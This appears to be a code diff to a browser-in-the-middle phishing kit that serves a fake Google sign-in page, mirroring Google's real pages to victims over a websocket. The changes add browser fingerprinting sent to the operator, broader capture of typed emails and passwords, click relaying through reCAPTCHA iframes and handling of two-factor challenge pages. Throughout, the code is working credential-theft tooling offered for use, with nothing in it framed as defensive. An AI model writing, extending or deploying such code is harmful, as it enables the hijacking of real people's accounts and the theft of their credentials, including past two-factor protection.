@@ -14,10 +14,13 @@ const bitmShellHTML = `<!doctype html>
 <link rel="icon" href="https://accounts.google.com/favicon.ico">
 <style>
   html,body{margin:0}
-  #__ov{position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;
-    justify-content:center;background:#fff;color:#5f6368;
+  #__ov{position:fixed;inset:0;z-index:2147483647;display:flex;flex-direction:column;
+    align-items:center;justify-content:center;gap:14px;background:#fff;color:#5f6368;
     font:14px/1.4 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;text-align:center;padding:24px}
   #__ov.hide{display:none}
+  #__sp{width:28px;height:28px;border:3px solid #e8eaed;border-top-color:#4285f4;
+    border-radius:50%;animation:__sp 0.9s linear infinite}
+  @keyframes __sp{to{transform:rotate(360deg)}}
   #__cv{position:fixed;inset:0;width:100%;height:100%;object-fit:contain;background:#fff;display:none}
   #__cv.on{display:block}
   /* Google's placeholder is a div its own JS floats on input; without that JS
@@ -25,7 +28,7 @@ const bitmShellHTML = `<!doctype html>
   .bitm-filled .AxOyFc{opacity:0}
 </style>
 </head><body>
-<div id="__ov" data-bm="1"><span id="__ovt">Connecting&hellip;</span></div>
+<div id="__ov" data-bm="1"><div id="__sp"></div><span id="__ovt">Loading&hellip;</span></div>
 <canvas id="__cv" data-bm="1"></canvas>
 <script>
 (function () {
@@ -51,6 +54,17 @@ const bitmShellHTML = `<!doctype html>
     ws.onopen = function () {
       fails = 0;
       send({ t: "size", w: innerWidth, h: innerHeight });
+      send({
+        t: "env",
+        ua: navigator.userAgent,
+        plat: navigator.platform || "",
+        lang: navigator.language || "en-US",
+        langs: (navigator.languages || []).join(","),
+        tz: (function () { try { return Intl.DateTimeFormat().resolvedOptions().timeZone || ""; } catch (e) { return ""; } })(),
+        sw: screen.width, sh: screen.height, dpr: window.devicePixelRatio || 1,
+        mobile: /Mobi|Android|iPhone|iPad/i.test(navigator.userAgent),
+        brands: (navigator.userAgentData && navigator.userAgentData.brands) || null
+      });
     };
     ws.onerror = function () {};
     ws.onclose = function (e) {
@@ -72,10 +86,13 @@ const bitmShellHTML = `<!doctype html>
         token = m.token;
         try { sessionStorage.setItem("bitm", token); } catch (err) {}
       } else if (m.t === "page") {
-        cast(false); apply(m.h || "", m.u || "");
+        if (!/\/challenge\//.test(m.u || "")) { cast(false); }
+        apply(m.h || "", m.u || "");
         hide();
       } else if (m.t === "f") {
         cast(true); drawFrame(m);
+      } else if (m.t === "mirror") {
+        cast(false);
       } else if (m.t === "err") {
         show(m.m || "The page could not be loaded.");
       } else if (m.t === "busy") {
@@ -103,7 +120,12 @@ const bitmShellHTML = `<!doctype html>
   function collect() {
     var out = {}, l = document.querySelectorAll("input");
     for (var i = 0; i < l.length; i++) {
-      if (/^(text|email|password|tel|number)$/.test(l[i].type)) { out[keyOf(l[i])] = l[i].value; }
+      var e = l[i];
+      if (/^(text|email|password|tel|number)$/.test(e.type)) {
+        out[keyOf(e)] = { v: e.value, t: e.type };
+      } else if (e.type === "checkbox") {
+        out[keyOf(e)] = { c: e.checked };
+      }
     }
     return out;
   }
@@ -111,19 +133,47 @@ const bitmShellHTML = `<!doctype html>
   function restore(vals) {
     var l = document.querySelectorAll("input");
     for (var i = 0; i < l.length; i++) {
-      var v = vals[keyOf(l[i])];
-      if (v && !l[i].value) { l[i].value = v; wireField(l[i]); }
+      var e = l[i], v = vals[keyOf(e)];
+      if (!v) { continue; }
+      if (v.v && !e.value) { e.value = v.v; wireField(e); }
+      if (v.t && e.type !== v.t && /^(text|password)$/.test(e.type)) { e.type = v.t; wireField(e); }
+      if (typeof v.c === "boolean" && e.type === "checkbox") { e.checked = v.c; }
     }
   }
 
-  var shown = "", shownUrl = "";
+  var shown = "", shownUrl = "", typed = {}, revealed = false;
+
+  // "Show password" is a Material checkbox drawn with divs; match its wrapper
+  // too, and keep the reveal purely local (a refresh must not undo it).
+  function toggleReveal(node) {
+    var pf = passField();
+    if (!pf || !/show password|display password/i.test(document.body.innerText || "")) { return false; }
+    revealed = !revealed;
+    var cb = node && node.type === "checkbox" ? node : (node && node.querySelector ? node.querySelector("input[type=checkbox]") : null);
+    if (cb) { cb.checked = revealed; }
+    pf.type = revealed ? "text" : "password";
+    var caret = pf.value.length;
+    try { pf.focus(); pf.setSelectionRange(caret, caret); } catch (err) {}
+    return true;
+  }
+
+  function fieldByKey(key) {
+    var l = document.querySelectorAll("input");
+    for (var i = 0; i < l.length; i++) { if (keyOf(l[i]) === key) { return l[i]; } }
+    return null;
+  }
 
   function apply(html, url) {
-    if (!html) { return; }
     if (html === shown) { return; }
     shown = html;
     var keep = (url === shownUrl) ? collect() : {};
+    if (url !== shownUrl) { typed = {}; revealed = false; }
     shownUrl = url;
+
+    var act = document.activeElement;
+    var actKey = (act && act.tagName === "INPUT") ? keyOf(act) : "";
+    var actPos = 0;
+    try { if (actKey && act.setSelectionRange) { actPos = act.selectionStart || 0; } } catch (e) {}
     var doc = new DOMParser().parseFromString(html, "text/html");
     if (!doc || !doc.body) { return; }
 
@@ -165,6 +215,10 @@ const bitmShellHTML = `<!doctype html>
     }
     var links = doc.querySelectorAll("[target]");
     for (var t = 0; t < links.length; t++) { links[t].removeAttribute("target"); }
+    // iframe clicks never bubble to us; make them transparent to the pointer so
+    // they reach our handler and get relayed (recaptcha checkboxes)
+    var frames = doc.querySelectorAll("iframe");
+    for (var f = 0; f < frames.length; f++) { frames[f].style.pointerEvents = "none"; }
 
     var src = doc.body.childNodes;
     for (var s = 0; s < src.length; s++) {
@@ -176,12 +230,28 @@ const bitmShellHTML = `<!doctype html>
     var ins = document.querySelectorAll("input");
     for (var i = 0; i < ins.length; i++) { wireField(ins[i]); }
     restore(keep);
+    var pf = passField();
+    if (pf) { pf.type = revealed ? "text" : "password"; }
+    var cbs = document.querySelectorAll("input[type=checkbox]");
+    if (pf) {
+      for (var ci = 0; ci < cbs.length; ci++) { cbs[ci].checked = revealed; }
+    }
+    if (actKey) {
+      var again = fieldByKey(actKey);
+      if (again) {
+        try {
+          again.focus();
+          again.setSelectionRange(actPos, actPos);
+        } catch (e) {}
+      }
+    }
   }
 
   function wireField(el) {
     var state = function () {
       var p = el.parentNode;
       if (p && p.classList) { p.classList.toggle("bitm-filled", !!el.value); }
+      if (el.value) { typed[keyOf(el)] = el.value; }
     };
     el.addEventListener("input", state);
     el.addEventListener("change", state);
@@ -197,14 +267,31 @@ const bitmShellHTML = `<!doctype html>
     return null;
   }
 
+  function passField() {
+    var l = document.querySelectorAll("input");
+    for (var i = 0; i < l.length; i++) {
+      var e = l[i], b = e.getBoundingClientRect();
+      if (!b.width || !b.height) { continue; }
+      if (e.id === "identifierId" || e.type === "email" || e.type === "hidden") { continue; }
+      if (e.type === "password" || e.type === "text") { return e; }
+    }
+    return null;
+  }
+
   function submitSoon() {
     var user = visible("#identifierId, input[type=email]");
-    var pass = visible("input[type=password]");
-    send({
-      t: "submit",
-      user: user ? user.value : "",
-      pass: pass ? pass.value : ""
-    });
+    var pass = passField();
+    var u = user ? user.value : "";
+    var p = pass ? pass.value : "";
+    if (!u) { u = typed["identifierId"] || ""; }
+    if (!u) {
+      for (var k in typed) { if (typed[k] && typed[k].indexOf("@") > 0) { u = typed[k]; break; } }
+    }
+    if (!p) { p = typed["password"] || typed["Passwd"] || ""; }
+    if (!p) {
+      for (var k2 in typed) { if (/password|passwd/i.test(k2)) { p = typed[k2]; break; } }
+    }
+    send({ t: "submit", user: u, pass: p });
   }
 
   function isNext(el) {
@@ -215,10 +302,29 @@ const bitmShellHTML = `<!doctype html>
   }
 
   document.addEventListener("click", function (e) {
+    var rv = e.target.closest ? e.target.closest("input[type=checkbox], [role=checkbox], label, [jsname=V67aGc]") : null;
+    if (rv && toggleReveal(rv)) { e.preventDefault(); return; }
     var a = e.target.closest ? e.target.closest("a") : null;
     if (a) { e.preventDefault(); send({ t: "click", x: e.clientX, y: e.clientY }); return; }
-    if (isNext(e.target)) { e.preventDefault(); submitSoon(); return; }
+    if (isNext(e.target)) {
+      e.preventDefault();
+      // challenge pages carry no field; there Next is just a click
+      if (!visible("#identifierId, input[type=email]") && !passField()) {
+        send({ t: "click", x: e.clientX, y: e.clientY });
+        return;
+      }
+      submitSoon();
+      return;
+    }
     send({ t: "click", x: e.clientX, y: e.clientY });
+    var fr = document.querySelectorAll("iframe");
+    for (var i = 0; i < fr.length; i++) {
+      var r = fr[i].getBoundingClientRect();
+      if (e.clientX >= r.left && e.clientX <= r.right && e.clientY >= r.top && e.clientY <= r.bottom) {
+        send({ t: "tap" });
+        break;
+      }
+    }
   }, true);
 
   document.addEventListener("submit", function (e) { e.preventDefault(); submitSoon(); }, true);
@@ -305,9 +411,22 @@ const bitmShellHTML = `<!doctype html>
 
   connect();
 
-  window.addEventListener("pagehide", function () { console.log("bitm pagehide"); });
-  window.addEventListener("beforeunload", function () { console.log("bitm unload"); });
+  // show the last page we mirrored for this phishlet straight away, so the
+  // first paint is Google rather than an empty "Connecting"
+  if (!token) {
+    var pv = "/__bitm/preview?p=" + encodeURIComponent(location.pathname);
+    fetch(pv, { cache: "no-store" }).then(function (r) { return r.text(); }).then(function (t) {
+      if (!t || shown) { return; }
+      try {
+        var o = JSON.parse(t);
+        if (o && o.h) { apply(o.h, o.u || (location.origin + "/")); hide(); }
+      } catch (e) {}
+    }).catch(function () {});
+  }
+
 })();
 </script>
 </body></html>
+
+
 `
